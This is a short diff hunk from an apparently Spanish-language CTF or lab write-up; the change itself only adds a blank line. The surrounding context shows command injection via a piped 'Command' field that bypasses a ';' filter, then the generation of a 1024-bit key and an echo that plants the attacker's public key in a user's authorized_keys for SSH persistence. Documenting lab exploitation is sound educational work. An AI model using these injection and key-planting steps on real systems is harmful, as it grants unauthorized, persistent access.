@@ -281,6 +281,7 @@ Como no podemos ejecutar multiples comandos ";" utilizaremos "|":
 	Command : echo test | mkdir /home/django/.ssh
 
 Ahora copiamos nuestra llave SSH, para ello hay que crear una llave SSH de 1024 ya que la de 2048 excedia el maximo de caracteres a introducir:
+
 	root@kali:/tmp# ssh-keygen -f test2 -t rsa -b 1024
 	echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAAAgQCbzg2USqeSVUbyUxDlMRa2q0Rdt0qTexnKC0uklMrjJRHLIAyII76fzKL0xHnD3QOWUMN3dDecINLt+zv77NvsCVP+IyFaEw9GGQyyOAsvi28xI7JC+LZRVK0JNSIF8+XagmBx8JeCkpeYcnNwoh1Rovoc149tbzMPPSfe6dOEgQ== root@kali" > /home/django/.ssh/authorized_keys 
 
